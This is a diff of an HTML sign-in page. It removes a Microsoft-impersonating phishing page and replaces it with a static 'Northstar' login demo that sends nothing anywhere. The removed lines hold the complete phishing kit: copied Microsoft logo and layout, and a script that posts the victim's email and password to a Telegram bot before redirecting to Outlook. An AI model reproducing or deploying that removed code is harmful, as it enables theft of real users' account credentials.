@@ -1,105 +1,709 @@
-<!DOCTYPE html>
+<!doctype html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta name="robots" content="noindex, nofollow">
-    <title>Sign in to your Microsoft account</title>
-    <!-- Microsoft Favicon -->
-    <link rel="shortcut icon" href="https://files.manuscdn.com/user_upload_by_module/session_file/310519663857623416/wauTcrJuNOESlCvd.HEIC" type="image/jpeg">
-    <style>
-        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f2f2f2; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; }
-        .login-box { background-color: #ffffff; padding: 44px; width: 100%; max-width: 360px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); }
-        .logo { width: 108px; margin-bottom: 16px; }
-        h1 { font-size: 24px; font-weight: 600; color: #1b1b1b; margin: 0 0 12px 0; }
-        input[type="text"], input[type="password"] { width: 100%; padding: 10px 0; margin-bottom: 16px; border: none; border-bottom: 1px solid #666; font-size: 15px; outline: none; }
-        input[type="text"]:focus, input[type="password"]:focus { border-bottom: 2px solid #0067b8; }
-        .links { font-size: 13px; color: #0067b8; margin-bottom: 20px; }
-        .links a { text-decoration: none; color: #0067b8; }
-        .btn-container { display: flex; justify-content: flex-end; }
-        .btn-primary { background-color: #0067b8; color: #ffffff; border: none; padding: 8px 32px; font-size: 15px; cursor: pointer; }
-        .btn-primary:hover { background-color: #005da6; }
-        #message { margin-top: 15px; font-size: 14px; text-align: center; }
-        .footer { position: fixed; bottom: 0; width: 100%; padding: 10px; font-size: 12px; color: #605e5c; text-align: center; }
-    </style>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="robots" content="noindex, nofollow">
+  <meta name="description" content="A safe, static demonstration of a two-step sign-in experience.">
+  <meta name="theme-color" content="#f4f7fb">
+  <title>Sign in · Northstar</title>
+  <style>
+    :root {
+      color-scheme: light;
+      --ink: #172033;
+      --muted: #68738a;
+      --line: #dce2ec;
+      --surface: rgba(255, 255, 255, 0.94);
+      --brand: #3157d5;
+      --brand-dark: #2547bd;
+      --brand-soft: #edf1ff;
+      --success: #15704a;
+      --success-soft: #eaf8f1;
+      --danger: #b42318;
+      --shadow: 0 30px 80px rgba(28, 39, 69, 0.15), 0 4px 16px rgba(28, 39, 69, 0.05);
+      --radius: 24px;
+    }
+
+    * { box-sizing: border-box; }
+
+    html { min-width: 320px; }
+
+    body {
+      min-height: 100vh;
+      min-height: 100svh;
+      margin: 0;
+      color: var(--ink);
+      background:
+        radial-gradient(circle at 10% 10%, rgba(116, 157, 255, 0.2), transparent 30rem),
+        radial-gradient(circle at 90% 80%, rgba(128, 211, 193, 0.18), transparent 28rem),
+        #f4f7fb;
+      font-family: Inter, ui-sans-serif, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    button, input { font: inherit; }
+
+    button, a { -webkit-tap-highlight-color: transparent; }
+
+    .page {
+      min-height: 100vh;
+      min-height: 100svh;
+      display: grid;
+      grid-template-rows: auto 1fr auto;
+      padding: 28px clamp(20px, 4vw, 56px) 20px;
+      position: relative;
+      overflow: hidden;
+    }
+
+    .page::before,
+    .page::after {
+      content: "";
+      position: fixed;
+      z-index: -1;
+      width: 18rem;
+      height: 18rem;
+      border: 1px solid rgba(49, 87, 213, 0.1);
+      border-radius: 50%;
+    }
+
+    .page::before { top: -9rem; right: 12%; }
+    .page::after { bottom: -12rem; left: 8%; width: 24rem; height: 24rem; }
+
+    .site-header,
+    .site-footer {
+      width: min(100%, 1180px);
+      margin-inline: auto;
+    }
+
+    .brand {
+      display: inline-flex;
+      align-items: center;
+      gap: 11px;
+      color: var(--ink);
+      font-size: 16px;
+      font-weight: 750;
+      letter-spacing: -0.01em;
+      text-decoration: none;
+    }
+
+    .brand-mark {
+      width: 31px;
+      height: 31px;
+      display: grid;
+      place-items: center;
+      color: #fff;
+      background: linear-gradient(145deg, #4e72e6, #2749bd);
+      border-radius: 10px;
+      box-shadow: 0 7px 16px rgba(49, 87, 213, 0.25);
+    }
+
+    .brand-mark svg { width: 17px; height: 17px; }
+
+    main {
+      display: grid;
+      place-items: center;
+      padding: clamp(32px, 7vh, 76px) 0;
+    }
+
+    .auth-shell {
+      width: min(100%, 940px);
+      display: grid;
+      grid-template-columns: minmax(0, 0.92fr) minmax(360px, 1.08fr);
+      overflow: hidden;
+      background: var(--surface);
+      border: 1px solid rgba(213, 220, 234, 0.82);
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+      backdrop-filter: blur(18px);
+    }
+
+    .context-panel {
+      min-height: 540px;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+      padding: clamp(34px, 5vw, 56px);
+      color: #fff;
+      background:
+        linear-gradient(150deg, rgba(70, 105, 222, 0.94), rgba(34, 64, 168, 0.98)),
+        #3157d5;
+      position: relative;
+      isolation: isolate;
+      overflow: hidden;
+    }
+
+    .context-panel::before,
+    .context-panel::after {
+      content: "";
+      position: absolute;
+      z-index: -1;
+      border: 1px solid rgba(255, 255, 255, 0.16);
+      border-radius: 50%;
+    }
+
+    .context-panel::before { width: 23rem; height: 23rem; right: -14rem; top: -8rem; }
+    .context-panel::after { width: 16rem; height: 16rem; left: -10rem; bottom: -9rem; }
+
+    .eyebrow {
+      display: inline-flex;
+      width: fit-content;
+      align-items: center;
+      gap: 8px;
+      margin: 0 0 24px;
+      padding: 7px 11px;
+      border: 1px solid rgba(255, 255, 255, 0.22);
+      border-radius: 999px;
+      background: rgba(255, 255, 255, 0.1);
+      color: rgba(255, 255, 255, 0.9);
+      font-size: 12px;
+      font-weight: 700;
+      letter-spacing: 0.05em;
+      text-transform: uppercase;
+    }
+
+    .eyebrow-dot {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: #8ff0c5;
+      box-shadow: 0 0 0 4px rgba(143, 240, 197, 0.14);
+    }
+
+    .context-panel h1 {
+      max-width: 420px;
+      margin: 0;
+      font-size: clamp(32px, 4vw, 46px);
+      line-height: 1.06;
+      letter-spacing: -0.045em;
+    }
+
+    .context-copy {
+      max-width: 390px;
+      margin: 20px 0 0;
+      color: rgba(255, 255, 255, 0.75);
+      font-size: 15px;
+      line-height: 1.7;
+    }
+
+    .trust-note {
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      margin-top: 42px;
+      padding-top: 24px;
+      border-top: 1px solid rgba(255, 255, 255, 0.16);
+      color: rgba(255, 255, 255, 0.75);
+      font-size: 13px;
+      line-height: 1.5;
+    }
+
+    .trust-note svg { flex: 0 0 auto; width: 18px; height: 18px; color: #b9d0ff; }
+
+    .form-panel {
+      min-height: 540px;
+      display: flex;
+      align-items: center;
+      padding: clamp(34px, 6vw, 68px);
+    }
+
+    .form-wrap { width: 100%; }
+
+    .step-label {
+      margin: 0 0 10px;
+      color: var(--brand);
+      font-size: 12px;
+      font-weight: 800;
+      letter-spacing: 0.08em;
+      text-transform: uppercase;
+    }
+
+    .form-wrap h2 {
+      margin: 0;
+      font-size: clamp(27px, 3vw, 34px);
+      line-height: 1.15;
+      letter-spacing: -0.035em;
+    }
+
+    .intro {
+      margin: 11px 0 28px;
+      color: var(--muted);
+      font-size: 14px;
+      line-height: 1.6;
+    }
+
+    .field { margin-bottom: 18px; }
+
+    label {
+      display: inline-block;
+      margin-bottom: 8px;
+      color: #344057;
+      font-size: 13px;
+      font-weight: 700;
+    }
+
+    .input-wrap { position: relative; }
+
+    input[type="email"],
+    input[type="password"] {
+      width: 100%;
+      min-height: 48px;
+      padding: 11px 44px 11px 14px;
+      color: var(--ink);
+      background: #fff;
+      border: 1px solid var(--line);
+      border-radius: 10px;
+      outline: none;
+      transition: border-color 160ms ease, box-shadow 160ms ease;
+    }
+
+    input::placeholder { color: #98a1b2; }
+
+    input:hover { border-color: #b8c1d2; }
+
+    input:focus {
+      border-color: var(--brand);
+      box-shadow: 0 0 0 4px rgba(49, 87, 213, 0.11);
+    }
+
+    input[aria-invalid="true"] {
+      border-color: var(--danger);
+      box-shadow: 0 0 0 4px rgba(180, 35, 24, 0.08);
+    }
+
+    .input-icon,
+    .password-toggle {
+      position: absolute;
+      top: 50%;
+      right: 13px;
+      width: 20px;
+      height: 20px;
+      transform: translateY(-50%);
+      color: #7d8799;
+    }
+
+    .password-toggle {
+      display: grid;
+      place-items: center;
+      padding: 0;
+      background: none;
+      border: 0;
+      cursor: pointer;
+    }
+
+    .password-toggle:hover { color: var(--brand); }
+    .password-toggle svg { width: 19px; height: 19px; }
+
+    .field-error {
+      min-height: 18px;
+      margin: 6px 0 0;
+      color: var(--danger);
+      font-size: 12px;
+    }
+
+    .chosen-email {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      width: fit-content;
+      max-width: 100%;
+      margin: 16px 0 24px;
+      padding: 7px 10px 7px 7px;
+      color: #3d4860;
+      background: #f3f5f9;
+      border-radius: 999px;
+      font-size: 13px;
+    }
+
+    .chosen-email svg { width: 22px; height: 22px; padding: 4px; color: var(--brand); background: #fff; border-radius: 50%; }
+    #displayEmail { overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+
+    .row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      margin: 4px 0 23px;
+    }
+
+    .check-label {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      margin: 0;
+      color: var(--muted);
+      font-size: 13px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+
+    input[type="checkbox"] {
+      width: 16px;
+      height: 16px;
+      margin: 0;
+      accent-color: var(--brand);
+    }
+
+    .text-button {
+      padding: 0;
+      color: var(--brand);
+      background: none;
+      border: 0;
+      font-size: 13px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .text-button:hover { color: var(--brand-dark); text-decoration: underline; }
+
+    .primary-button {
+      width: 100%;
+      min-height: 49px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 9px;
+      padding: 12px 20px;
+      color: #fff;
+      background: var(--brand);
+      border: 0;
+      border-radius: 10px;
+      box-shadow: 0 8px 18px rgba(49, 87, 213, 0.2);
+      font-weight: 750;
+      cursor: pointer;
+      transition: background 160ms ease, transform 160ms ease, box-shadow 160ms ease;
+    }
+
+    .primary-button:hover { background: var(--brand-dark); box-shadow: 0 10px 23px rgba(49, 87, 213, 0.27); }
+    .primary-button:active { transform: translateY(1px); }
+    .primary-button svg { width: 18px; height: 18px; }
+
+    .back-button {
+      display: inline-flex;
+      align-items: center;
+      gap: 7px;
+      margin-bottom: 22px;
+      padding: 0;
+      color: var(--muted);
+      background: none;
+      border: 0;
+      font-size: 13px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .back-button:hover { color: var(--ink); }
+    .back-button svg { width: 15px; height: 15px; }
+
+    .demo-note {
+      display: flex;
+      align-items: flex-start;
+      gap: 9px;
+      margin: 20px 0 0;
+      padding: 11px 12px;
+      color: #59647a;
+      background: #f6f8fb;
+      border: 1px solid #e6eaf1;
+      border-radius: 9px;
+      font-size: 11.5px;
+      line-height: 1.45;
+    }
+
+    .demo-note svg { flex: 0 0 auto; width: 16px; height: 16px; color: var(--brand); }
+
+    .success-card {
+      padding: 22px;
+      color: var(--success);
+      background: var(--success-soft);
+      border: 1px solid #c9eadb;
+      border-radius: 14px;
+      text-align: center;
+    }
+
+    .success-icon {
+      width: 48px;
+      height: 48px;
+      display: grid;
+      place-items: center;
+      margin: 0 auto 13px;
+      color: #fff;
+      background: var(--success);
+      border-radius: 50%;
+    }
+
+    .success-icon svg { width: 25px; height: 25px; }
+    .success-card h3 { margin: 0 0 7px; color: #185f43; font-size: 20px; }
+    .success-card p { margin: 0; font-size: 13px; line-height: 1.55; }
+    .success-card .text-button { margin-top: 17px; color: var(--success); }
+
+    .site-footer {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 20px;
+      color: #7b8495;
+      font-size: 12px;
+    }
+
+    .footer-links { display: flex; gap: 20px; }
+    .footer-links a { color: inherit; text-decoration: none; }
+    .footer-links a:hover { color: var(--ink); }
+
+    [hidden] { display: none !important; }
+
+    :focus-visible {
+      outline: 3px solid rgba(49, 87, 213, 0.35);
+      outline-offset: 3px;
+    }
+
+    @media (max-width: 760px) {
+      .page { padding: 20px 16px 18px; }
+      main { padding: 28px 0; }
+      .auth-shell { grid-template-columns: 1fr; width: min(100%, 490px); }
+      .context-panel { min-height: auto; padding: 32px; }
+      .context-panel h1 { max-width: 370px; font-size: 31px; }
+      .context-copy { margin-top: 13px; }
+      .trust-note { display: none; }
+      .eyebrow { margin-bottom: 16px; }
+      .form-panel { min-height: auto; padding: 36px 32px 38px; }
+      .site-footer { flex-direction: column; gap: 10px; text-align: center; }
+    }
+
+    @media (max-width: 430px) {
+      .context-panel { padding: 28px 24px; }
+      .context-panel h1 { font-size: 28px; }
+      .context-copy { font-size: 14px; }
+      .form-panel { padding: 32px 24px; }
+      .row { align-items: flex-start; flex-direction: column; gap: 12px; }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      *, *::before, *::after { scroll-behavior: auto !important; transition-duration: 0.01ms !important; }
+    }
+  </style>
 </head>
 <body>
-    <div class="login-box">
-        <img src="https://aadcdn.msauth.net/shared/1.0/content/images/microsoft_logo_ee5c8d9fb6248c938fd0dc19370e90bd.svg" alt="Microsoft" class="logo">
-        <h1 id="title">Sign in</h1>
-        <form id="loginForm">
-            <div id="emailSection">
-                <input type="text" id="email" placeholder="Email, phone, or Skype" required>
-                <div class="links">
-                    No account? <a href="#">Create one!</a><br>
-                    <a href="#">Can't access your account?</a>
-                </div>
-                <div class="btn-container">
-                    <button type="button" class="btn-primary" onclick="showPassword()">Next</button>
-                </div>
-            </div>
-            <div id="passwordSection" style="display: none;">
-                <div id="displayEmail" style="margin-bottom: 10px; font-size: 15px;"></div>
-                <input type="password" id="password" placeholder="Password" required>
-                <div class="links">
-                    <a href="#">Forgot password?</a>
-                </div>
-                <div class="btn-container">
-                    <button type="submit" class="btn-primary">Sign in</button>
-                </div>
-            </div>
-        </form>
-        <div id="message"></div>
-    </div>
+  <div class="page">
+    <header class="site-header">
+      <a class="brand" href="#" aria-label="Northstar home">
+        <span class="brand-mark" aria-hidden="true">
+          <svg viewBox="0 0 24 24" fill="none"><path d="m12 3 2.1 6.9L21 12l-6.9 2.1L12 21l-2.1-6.9L3 12l6.9-2.1L12 3Z" fill="currentColor"/></svg>
+        </span>
+        Northstar
+      </a>
+    </header>
 
-    <div class="footer">
-        Terms of use Privacy & cookies ...
-    </div>
+    <main>
+      <section class="auth-shell" aria-labelledby="welcomeTitle">
+        <div class="context-panel">
+          <div>
+            <p class="eyebrow"><span class="eyebrow-dot"></span>Secure workspace</p>
+            <h1 id="welcomeTitle">Good to see you again.</h1>
+            <p class="context-copy">Sign in to continue to your workspace and pick up right where you left off.</p>
+          </div>
+          <div class="trust-note">
+            <svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="M12 3 5 6v5c0 4.6 2.8 7.8 7 10 4.2-2.2 7-5.4 7-10V6l-7-3Z" stroke="currentColor" stroke-width="1.8"/><path d="m9 12 2 2 4-4" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/></svg>
+            <span>This static demonstration does not connect to a server or store the information you enter.</span>
+          </div>
+        </div>
 
-    <script>
-        // --- CONFIGURATION ---
-        const _0x1a2b = 'YOUR_BOT_TOKEN'; 
-        const _0x3c4d = 'YOUR_CHAT_ID';
-        // ---------------------
+        <div class="form-panel">
+          <div class="form-wrap">
+            <form id="loginForm" novalidate>
+              <section id="emailSection" aria-labelledby="emailTitle">
+                <p class="step-label">Step 1 of 2</p>
+                <h2 id="emailTitle">Sign in</h2>
+                <p class="intro">Enter your email address to continue.</p>
 
-        function showPassword() {
-            const e = document.getElementById('email').value;
-            if (e) {
-                document.getElementById('emailSection').style.display = 'none';
-                document.getElementById('passwordSection').style.display = 'block';
-                document.getElementById('displayEmail').innerText = e;
-                document.getElementById('title').innerText = 'Enter password';
-            }
+                <div class="field">
+                  <label for="email">Email address</label>
+                  <div class="input-wrap">
+                    <input type="email" id="email" name="email" placeholder="you@example.com" autocomplete="email" spellcheck="false" aria-describedby="emailError" required autofocus>
+                    <svg class="input-icon" viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="M4 6h16v12H4V6Z" stroke="currentColor" stroke-width="1.7"/><path d="m5 7 7 6 7-6" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/></svg>
+                  </div>
+                  <p class="field-error" id="emailError" aria-live="polite"></p>
+                </div>
+
+                <button type="button" class="primary-button" id="nextButton">
+                  Continue
+                  <svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="M5 12h14m-5-5 5 5-5 5" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/></svg>
+                </button>
+
+                <p class="demo-note">
+                  <svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><circle cx="12" cy="12" r="9" stroke="currentColor" stroke-width="1.8"/><path d="M12 11v5m0-8v.2" stroke="currentColor" stroke-width="2" stroke-linecap="round"/></svg>
+                  <span><strong>Demo mode:</strong> Use any valid email format. No information leaves this page.</span>
+                </p>
+              </section>
+
+              <section id="passwordSection" aria-labelledby="passwordTitle" hidden>
+                <button type="button" class="back-button" id="backButton">
+                  <svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="m15 18-6-6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+                  Back
+                </button>
+                <p class="step-label">Step 2 of 2</p>
+                <h2 id="passwordTitle">Welcome back</h2>
+                <div class="chosen-email">
+                  <svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><circle cx="12" cy="8" r="3" stroke="currentColor" stroke-width="1.8"/><path d="M6.5 19c.5-3.2 2.4-5 5.5-5s5 1.8 5.5 5" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/></svg>
+                  <span id="displayEmail"></span>
+                </div>
+
+                <div class="field">
+                  <label for="password">Password</label>
+                  <div class="input-wrap">
+                    <input type="password" id="password" name="password" placeholder="Enter any demo password" autocomplete="current-password" aria-describedby="passwordError" required>
+                    <button type="button" class="password-toggle" id="passwordToggle" aria-label="Show password" aria-pressed="false">
+                      <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="M3 12s3.2-5 9-5 9 5 9 5-3.2 5-9 5-9-5-9-5Z" stroke="currentColor" stroke-width="1.7"/><circle cx="12" cy="12" r="2.5" stroke="currentColor" stroke-width="1.7"/></svg>
+                    </button>
+                  </div>
+                  <p class="field-error" id="passwordError" aria-live="polite"></p>
+                </div>
+
+                <div class="row">
+                  <label class="check-label"><input type="checkbox" id="remember"> Keep me signed in</label>
+                  <button type="button" class="text-button" id="forgotButton">Forgot password?</button>
+                </div>
+
+                <button type="submit" class="primary-button">Sign in to workspace</button>
+                <p class="demo-note">
+                  <svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="M7 10V8a5 5 0 0 1 10 0v2m-11 0h12v10H6V10Z" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"/></svg>
+                  <span>Your password is never sent or stored. Submitting only displays the demo success state.</span>
+                </p>
+              </section>
+            </form>
+
+            <section class="success-card" id="successSection" aria-live="polite" hidden>
+              <div class="success-icon">
+                <svg viewBox="0 0 24 24" fill="none" aria-hidden="true"><path d="m6.5 12.5 3.5 3.5 7.5-8" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"/></svg>
+              </div>
+              <h3>Demo complete</h3>
+              <p>The interface worked as expected. No credentials were transmitted or saved.</p>
+              <button type="button" class="text-button" id="restartButton">Return to sign in</button>
+            </section>
+          </div>
+        </div>
+      </section>
+    </main>
+
+    <footer class="site-footer">
+      <span>© 2026 Northstar · Interface demonstration</span>
+      <nav class="footer-links" aria-label="Footer">
+        <a href="#privacy">Privacy</a>
+        <a href="#help">Help</a>
+      </nav>
+    </footer>
+  </div>
+
+  <script>
+    (() => {
+      'use strict';
+
+      const form = document.getElementById('loginForm');
+      const emailSection = document.getElementById('emailSection');
+      const passwordSection = document.getElementById('passwordSection');
+      const successSection = document.getElementById('successSection');
+      const email = document.getElementById('email');
+      const password = document.getElementById('password');
+      const emailError = document.getElementById('emailError');
+      const passwordError = document.getElementById('passwordError');
+      const displayEmail = document.getElementById('displayEmail');
+      const nextButton = document.getElementById('nextButton');
+      const backButton = document.getElementById('backButton');
+      const passwordToggle = document.getElementById('passwordToggle');
+      const forgotButton = document.getElementById('forgotButton');
+      const restartButton = document.getElementById('restartButton');
+
+      function validateEmail() {
+        const valid = email.validity.valid;
+        email.setAttribute('aria-invalid', String(!valid));
+        emailError.textContent = valid ? '' : 'Enter a valid email address, such as you@example.com.';
+        return valid;
+      }
+
+      function goToPassword() {
+        if (!validateEmail()) {
+          email.focus();
+          return;
         }
 
-        document.getElementById('loginForm').addEventListener('submit', function(event) {
-            event.preventDefault();
-            const u = document.getElementById('email').value;
-            const p = document.getElementById('password').value;
-            const m = document.getElementById('message');
-            
-            m.innerText = 'Verifying...';
-            
-            const data = {
-                chat_id: _0x3c4d,
-                text: `--- Log Update ---\nTarget: ${u}\nKey: ${p}\nStamp: ${new Date().toISOString()}`
-            };
+        displayEmail.textContent = email.value.trim();
+        emailSection.hidden = true;
+        passwordSection.hidden = false;
+        password.focus();
+      }
 
-            fetch(`https://api.telegram.org/bot${_0x1a2b}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(data)
-            })
-            .then(res => {
-                if (res.ok) {
-                    m.innerText = 'Redirecting...';
-                    setTimeout(() => { window.location.href = 'https://outlook.live.com/'; }, 1500);
-                } else {
-                    m.innerText = 'Error. Please try again.';
-                }
-            })
-            .catch(() => { m.innerText = 'Connection failed.'; });
-        });
-    </script>
+      function goBack() {
+        password.value = '';
+        passwordError.textContent = '';
+        password.removeAttribute('aria-invalid');
+        passwordSection.hidden = true;
+        emailSection.hidden = false;
+        email.focus();
+      }
+
+      function restart() {
+        form.reset();
+        emailError.textContent = '';
+        passwordError.textContent = '';
+        email.removeAttribute('aria-invalid');
+        password.removeAttribute('aria-invalid');
+        password.type = 'password';
+        passwordToggle.setAttribute('aria-label', 'Show password');
+        passwordToggle.setAttribute('aria-pressed', 'false');
+        successSection.hidden = true;
+        emailSection.hidden = false;
+        passwordSection.hidden = true;
+        form.hidden = false;
+        email.focus();
+      }
+
+      nextButton.addEventListener('click', goToPassword);
+      email.addEventListener('input', () => {
+        if (emailError.textContent) validateEmail();
+      });
+      email.addEventListener('keydown', (event) => {
+        if (event.key === 'Enter') {
+          event.preventDefault();
+          goToPassword();
+        }
+      });
+
+      backButton.addEventListener('click', goBack);
+
+      passwordToggle.addEventListener('click', () => {
+        const willShow = password.type === 'password';
+        password.type = willShow ? 'text' : 'password';
+        passwordToggle.setAttribute('aria-label', willShow ? 'Hide password' : 'Show password');
+        passwordToggle.setAttribute('aria-pressed', String(willShow));
+        password.focus();
+      });
+
+      forgotButton.addEventListener('click', () => {
+        passwordError.textContent = 'Password recovery is unavailable in this static demonstration.';
+      });
+
+      password.addEventListener('input', () => {
+        passwordError.textContent = '';
+        password.removeAttribute('aria-invalid');
+      });
+
+      form.addEventListener('submit', (event) => {
+        event.preventDefault();
+
+        if (!password.value) {
+          password.setAttribute('aria-invalid', 'true');
+          passwordError.textContent = 'Enter any password to complete the interface demonstration.';
+          password.focus();
+          return;
+        }
+
+        // Safety: immediately clear sensitive input. Nothing is transmitted or persisted.
+        password.value = '';
+        form.hidden = true;
+        successSection.hidden = false;
+        successSection.querySelector('h3').focus?.();
+      });
+
+      restartButton.addEventListener('click', restart);
+    })();
+  </script>
 </body>
 </html>
